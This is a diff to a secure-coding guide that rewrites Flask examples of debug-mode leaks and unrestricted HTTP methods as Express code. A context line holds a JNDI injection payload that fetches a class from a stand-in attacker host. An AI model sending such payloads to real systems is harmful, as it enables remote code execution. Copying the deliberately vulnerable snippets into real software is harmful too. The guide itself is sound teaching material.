@@ -220,45 +220,58 @@ X-Api-Version: ${jndi:ldap://attacker.com/Malicious.class}
 
 ### ❌ Vulnerable: Debug Mode in Production
 
-```python
-# ❌ VULNERABLE – Debug mode exposes stack traces
-from flask import Flask
+```typescript
+import express from "express";
 
-app = Flask(__name__)
-app.config['DEBUG'] = True           # ⚠️ Debug mode!
-app.config['SECRET_KEY'] = 'dev'     # ⚠️ Weak secret!
-app.config['PROPAGATE_EXCEPTIONS'] = True  # ⚠️ Leaks errors!
+const app = express();
 
-@app.errorhandler(Exception)
-def handle_error(error):
-    # ⚠️ Returns full error details to client
-    return jsonify({
-        "error": str(error),
-        "type": type(error).__name__,
-        "traceback": traceback.format_exc()  # Stack trace exposed!
-    }), 500
+// ❌ VULNERABLE – Debug mode exposes stack traces
+app.set("env", "development"); // ⚠️ Debug mode!
+
+app.use(
+  (
+    err: Error,
+    req: express.Request,
+    res: express.Response,
+    next: express.NextFunction,
+  ) => {
+    // ⚠️ Returns full error details to client
+    res.status(500).json({
+      error: err.message,
+      type: err.constructor.name,
+      stack: err.stack, // Stack trace exposed!
+    });
+  },
+);
 ```
 
 ### ✅ Secure: Production Configuration
 
-```python
-# ✅ SECURE – Production-ready configuration
-import os
+```typescript
+import express from "express";
+import { v4 as uuidv4 } from "uuid";
 
-app = Flask(__name__)
-app.config['DEBUG'] = False          # ✅ No debug mode
-app.config['TESTING'] = False        # ✅ No testing mode
-app.config['SECRET_KEY'] = os.environ['SECRET_KEY']  # ✅ Strong, env-based
-app.config['PROPAGATE_EXCEPTIONS'] = False  # ✅ Don't leak errors
+const app = express();
 
-@app.errorhandler(Exception)
-def handle_error(error):
-    # ✅ Log internally, return generic message to client
-    app.logger.error(f"Unhandled error: {error}", exc_info=True)
-    return jsonify({
-        "error": "An internal error occurred",
-        "request_id": generate_request_id()  # For support reference
-    }), 500
+// ✅ SECURE – Production-ready configuration
+app.set("env", "production"); // ✅ No debug mode
+app.disable("x-powered-by"); // ✅ Don't reveal framework
+
+app.use(
+  (
+    err: Error,
+    req: express.Request,
+    res: express.Response,
+    next: express.NextFunction,
+  ) => {
+    // ✅ Log internally, return generic message to client
+    console.error(`Unhandled error: ${err.message}`, err.stack);
+    res.status(500).json({
+      error: "An internal error occurred",
+      requestId: uuidv4(), // For support reference
+    });
+  },
+);
 ```
 
 ### ❌ Vulnerable: Missing Security Headers
@@ -322,25 +335,27 @@ app.get("/api/data", (req, res) => {
 
 ### ❌ Vulnerable: HTTP Method Not Restricted
 
-```python
-# ❌ VULNERABLE – All HTTP methods accepted
-@app.route('/api/public/info', methods=['GET', 'POST', 'PUT', 'DELETE', 'PATCH'])
-def public_info():
-    return jsonify({"version": "1.0"})
+```typescript
+// ❌ VULNERABLE – All HTTP methods accepted
+app.all("/api/public/info", (req: Request, res: Response) => {
+  // ⚠️ Accepts GET, POST, PUT, DELETE, PATCH...
+  res.json({ version: "1.0" });
+});
 ```
 
 ### ✅ Secure: Restricted HTTP Methods
 
-```python
-# ✅ SECURE – Only necessary methods allowed
-@app.route('/api/public/info', methods=['GET'])  # ✅ Only GET
-def public_info():
-    return jsonify({"version": "1.0"})
+```typescript
+// ✅ SECURE – Only necessary methods allowed
+app.get("/api/public/info", (req: Request, res: Response) => {
+  // ✅ Only GET
+  res.json({ version: "1.0" });
+});
 
-# ✅ Handle unsupported methods globally
-@app.errorhandler(405)
-def method_not_allowed(e):
-    return jsonify({"error": "Method not allowed"}), 405
+// ✅ Handle unsupported methods globally
+app.use((req: Request, res: Response) => {
+  res.status(405).json({ error: "Method not allowed" });
+});
 ```
 
 ---
